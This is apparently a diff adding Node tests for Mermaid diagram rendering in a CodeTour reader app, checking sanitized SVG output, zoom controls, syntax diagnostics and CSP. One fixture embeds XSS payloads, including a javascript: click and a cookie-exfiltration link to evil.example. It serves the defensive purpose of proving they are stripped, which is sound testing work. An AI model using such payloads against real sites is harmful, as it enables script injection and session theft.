@@ -9,7 +9,10 @@
  * invalid identifiers and out-of-workspace access refused without mutating
  * the selection (ticket #460); sanitized rich HTML and images through the
  * shared ADR 0007 pipeline, hostile-markup filtering, the bundle's CSP with
- * its per-read script nonce, and unavailable-image degradation (ticket #466).
+ * its per-read script nonce, and unavailable-image degradation (ticket #466);
+ * Mermaid diagrams drawn as sanitized SVG through the shared renderer, the
+ * bundle's zoom/reset controls, invalid-syntax diagnostics and hostile-fence
+ * sandboxing (ticket #467).
  */
 import test from "node:test";
 import assert from "node:assert/strict";
@@ -428,6 +431,234 @@ test("dangerous markup is filtered and the served bundle loads nothing external"
       bundle.includes(`<script type="module" crossorigin nonce="${nonce}">`),
       "the inlined module script carries the same nonce as the policy"
     );
+  });
+});
+
+test("an existing Mermaid diagram reaches the reader as a sanitized SVG image through the shared pipeline", { timeout: 20000 }, async () => {
+  // Ticket #467, criterion 1 (display): a captioned Mermaid fence in a real
+  // Tour is drawn by the one shared description renderer (ADR 0045 rasterized
+  // mode — the bundle has no Mermaid runtime of its own) and travels through
+  // the shared ADR 0007 pipeline. Observed at the MCP seam, not internals.
+  await withMcpAppServer({ "diagram.tour": {
+    title: "Diagram fixture",
+    steps: [
+      {
+        title: "Diagram step",
+        description: [
+          "# Architecture",
+          "",
+          "Before the diagram.",
+          "",
+          "**Diagram — Flow**",
+          "```mermaid",
+          "flowchart TD",
+          "  A[Start] --> B[End]",
+          "```",
+          "",
+          "After the diagram."
+        ].join("\n"),
+        file: "src/first.ts",
+        line: 1
+      },
+      { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
+    ]
+  } }, async ({ client }) => {
+    const opened = await client.callTool({ name: "show_codetour", arguments: {} });
+    assert.notEqual(opened.isError, true);
+    const step = opened.structuredContent?.step;
+    assert.equal(step?.title, "Diagram step");
+    const html = step?.descriptionHtml ?? "";
+    const image = html.match(/<img[^>]+src="data:image\/svg\+xml;base64,([A-Za-z0-9+/=]+)"[^>]*>/);
+    assert.ok(image, "the Mermaid fence is drawn as an inline sanitized SVG image");
+    assert.match(html, /alt="Diagram — Flow"/, "the caption becomes the image alt text");
+    assert.match(html, /Before the diagram\./, "the text before the diagram survives");
+    assert.match(html, /After the diagram\./, "the text after the diagram survives");
+
+    const svg = Buffer.from(image[1], "base64").toString("utf8");
+    assert.match(svg, /<svg/, "the data URI decodes to an SVG document");
+    assert.match(svg, /Start/, "the diagram content is actually drawn");
+    assert.doesNotMatch(svg, /<script|onload=|javascript:/i, "the drawn SVG is sanitized");
+
+    // The prepared Markdown stays available as the text fallback.
+    assert.match(step?.description ?? "", /!\[Diagram — Flow\]\(data:image\/svg\+xml;base64,/);
+
+    // Navigation past the diagram step and back still works.
+    const id = opened.structuredContent?.selectedTourId;
+    const second = await client.callTool({
+      name: "codetour_step", arguments: { tourId: id, stepIndex: 1 }
+    });
+    assert.notEqual(second.isError, true);
+    assert.equal(second.structuredContent?.step?.title, "Plain step");
+    const back = await client.callTool({
+      name: "codetour_step", arguments: { tourId: id, stepIndex: 0 }
+    });
+    assert.notEqual(back.isError, true);
+    assert.match(back.structuredContent?.step?.descriptionHtml ?? "", /data:image\/svg\+xml;base64,/);
+  });
+});
+
+test("the served bundle carries diagram zoom and reset controls under its existing CSP", { timeout: 20000 }, async () => {
+  // Ticket #467, criterion 1 (zoom, pan, reset): the single-file bundle
+  // exposes per-diagram controls — zoom in, zoom out and reset — as static
+  // template markup the view clones around each drawn diagram; pan is a
+  // pointer drag on the diagram image itself. Observed on the served
+  // resource, not through internals. The controls run inside the same
+  // nonce'd module script, so the #466 CSP needs no new origin.
+  await withMcpAppServer({ "plain.tour": {
+    title: "Plain fixture",
+    steps: [{ title: "Plain step", description: "Plain description", file: "src/a.ts", line: 1 }]
+  } }, async ({ client }) => {
+    const resource = await client.readResource({ uri: "ui://codetour/reader" });
+    const bundle = resource.contents[0]?.text ?? "";
+    assert.match(bundle, /<template id="diagram-controls">/, "the bundle carries the diagram controls template");
+    assert.match(bundle, /data-diagram-action="zoom-in"/, "a zoom-in control exists");
+    assert.match(bundle, /data-diagram-action="zoom-out"/, "a zoom-out control exists");
+    assert.match(bundle, /data-diagram-action="reset"/, "a reset control exists");
+
+    // The #466 policy is unchanged: no new origin is needed for the controls.
+    const csp = bundle.match(/<meta[^>]+http-equiv="Content-Security-Policy"[^>]+content="([^"]+)"/i)?.[1] ?? "";
+    assert.match(csp, /default-src 'none'/, "everything is still denied by default");
+    assert.match(csp, /img-src data:/, "diagram images still load from data: URIs only");
+    assert.doesNotMatch(csp, /img-src[^;]*https?:/i, "no external image origin was added");
+    assert.doesNotMatch(csp, /script-src[^;]*'unsafe-inline'/, "scripts still require the per-read nonce");
+  });
+});
+
+test("an invalid Mermaid syntax gives a readable diagnostic without blocking the description or navigation", { timeout: 20000 }, async () => {
+  // Ticket #467, criterion 2: a captioned fence whose Mermaid source does not
+  // parse is replaced by the shared renderer's compact warning, inline in the
+  // description — the surrounding text and step navigation stay usable, and
+  // no model call is involved (the reading path imports no agent client).
+  await withMcpAppServer({ "broken.tour": {
+    title: "Broken diagram fixture",
+    steps: [
+      {
+        title: "Broken diagram step",
+        description: [
+          "# Readable heading",
+          "",
+          "Text before the broken diagram.",
+          "",
+          "**Diagram — Broken**",
+          "```mermaid",
+          "flowchart TD",
+          "  A[broken --> B[",
+          "```",
+          "",
+          "Text after the broken diagram."
+        ].join("\n"),
+        file: "src/first.ts",
+        line: 1
+      },
+      { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
+    ]
+  } }, async ({ client }) => {
+    const opened = await client.callTool({ name: "show_codetour", arguments: {} });
+    assert.notEqual(opened.isError, true, "the invalid diagram does not fail the reading");
+    const step = opened.structuredContent?.step;
+    assert.equal(step?.title, "Broken diagram step");
+    const html = step?.descriptionHtml ?? "";
+    assert.match(html, /could not be rendered/, "the shared compact warning is shown inline");
+    assert.match(html, /<h1>Readable heading<\/h1>/, "the rest of the description still renders");
+    assert.match(html, /Text before the broken diagram\./, "the text before survives");
+    assert.match(html, /Text after the broken diagram\./, "the text after survives");
+    assert.doesNotMatch(html, /data:image\/svg\+xml;base64,/, "no broken image element is emitted");
+
+    // Navigation on the same reading still works, in both directions.
+    const id = opened.structuredContent?.selectedTourId;
+    const second = await client.callTool({
+      name: "codetour_step", arguments: { tourId: id, stepIndex: 1 }
+    });
+    assert.notEqual(second.isError, true);
+    assert.equal(second.structuredContent?.selectedIndex, 1);
+    assert.equal(second.structuredContent?.step?.title, "Plain step");
+    const back = await client.callTool({
+      name: "codetour_step", arguments: { tourId: id, stepIndex: 0 }
+    });
+    assert.notEqual(back.isError, true);
+    assert.equal(back.structuredContent?.selectedIndex, 0);
+    assert.match(back.structuredContent?.step?.descriptionHtml ?? "", /could not be rendered/);
+  });
+});
+
+test("a malicious Mermaid diagram is sandboxed: sanitized SVG, no external reference, no model call", { timeout: 20000 }, async () => {
+  // Ticket #467, criterion 3: a captioned fence carrying script injection in
+  // labels and javascript:/https: click callbacks still renders — and what
+  // reaches the reader is the shared renderer's sanitized SVG (mermaid
+  // securityLevel "strict" + sanitizeSvg), inside a bundle whose CSP denies
+  // every external origin. The reading path exposes only read-only
+  // discovery/rendering tools and imports no agent or model client, so no
+  // model call is possible in this flow; the test exercises the complete
+  // read-and-navigate flow with no agent configured.
+  await withMcpAppServer({ "evil.tour": {
+    title: "Hostile diagram fixture",
+    steps: [
+      {
+        title: "Hostile diagram step",
+        description: [
+          "Text before the hostile diagram.",
+          "",
+          "**Diagram — Attack**",
+          "```mermaid",
+          "flowchart TD",
+          "  A[\"<script>alert(1)</script>\"] --> B[\"<img src=x onerror=alert(1)>\"]",
+          "  click A \"javascript:alert(1)\"",
+          "  click B \"https://evil.example/exfil?d=document.cookie\"",
+          "```",
+          "",
+          "Text after the hostile diagram."
+        ].join("\n"),
+        file: "src/first.ts",
+        line: 1
+      },
+      { title: "Plain step", description: "Second description", file: "src/second.ts", line: 2 }
+    ]
+  } }, async ({ client }) => {
+    const opened = await client.callTool({ name: "show_codetour", arguments: {} });
+    assert.notEqual(opened.isError, true, "the hostile diagram does not fail the reading");
+    const html = opened.structuredContent?.step?.descriptionHtml ?? "";
+    assert.doesNotMatch(html, /<script|onerror=|onclick=|onload=|href="javascript:|href="http/i,
+      "no executable markup or external href reaches the description HTML");
+    assert.match(html, /Text before the hostile diagram\./, "the text before survives");
+    assert.match(html, /Text after the hostile diagram\./, "the text after survives");
+
+    // The diagram still renders: what must be proven is that a REAL render is
+    // sanitized, not merely that a rejected fence shows a warning.
+    const image = html.match(/<img[^>]+src="data:image\/svg\+xml;base64,([A-Za-z0-9+/=]+)"[^>]*>/);
+    assert.ok(image, "the hostile fence still renders as an SVG image");
+    const svg = Buffer.from(image[1], "base64").toString("utf8");
+    assert.doesNotMatch(svg, /<script|<foreignObject|<iframe|<image|javascript:/i,
+      "the drawn SVG carries no script, embedded document, image or javascript: URI");
+    assert.doesNotMatch(svg, /\son[a-z]+\s*=/i, "the drawn SVG carries no event-handler attribute");
+    assert.doesNotMatch(svg, /(?:xlink:)?href="(?!#)[^"]*"/i,
+      "the drawn SVG carries no external href (only fragment references may remain)");
+    assert.doesNotMatch(svg, /url\((?!#)[^)]*\)/i,
+      "the drawn SVG carries no external CSS url() reference");
+    assert.doesNotMatch(svg, /evil\.example|alert\(/, "the attack payload is nowhere in the output");
+
+    // Navigation on the same reading still works, in both directions.
+    const id = opened.structuredContent?.selectedTourId;
+    const second = await client.callTool({
+      name: "codetour_step", arguments: { tourId: id, stepIndex: 1 }
+    });
+    assert.notEqual(second.isError, true);
+    assert.equal(second.structuredContent?.step?.title, "Plain step");
+    const back = await client.callTool({
+      name: "codetour_step", arguments: { tourId: id, stepIndex: 0 }
+    });
+    assert.notEqual(back.isError, true);
+    assert.equal(back.structuredContent?.selectedIndex, 0);
+
+    // The served bundle still denies every external origin, so even a
+    // sanitizer regression could not turn into a network request.
+    const resource = await client.readResource({ uri: "ui://codetour/reader" });
+    const bundle = resource.contents[0]?.text ?? "";
+    const csp = bundle.match(/<meta[^>]+http-equiv="Content-Security-Policy"[^>]+content="([^"]+)"/i)?.[1] ?? "";
+    assert.match(csp, /default-src 'none'/);
+    assert.match(csp, /img-src data:/);
+    assert.doesNotMatch(csp, /img-src[^;]*https?:/i);
+    assert.doesNotMatch(bundle, /<script[^>]+src="https?:/i, "no external script");
+    assert.doesNotMatch(bundle, /<link[^>]+href="https?:/i, "no external stylesheet");
   });
 });
 
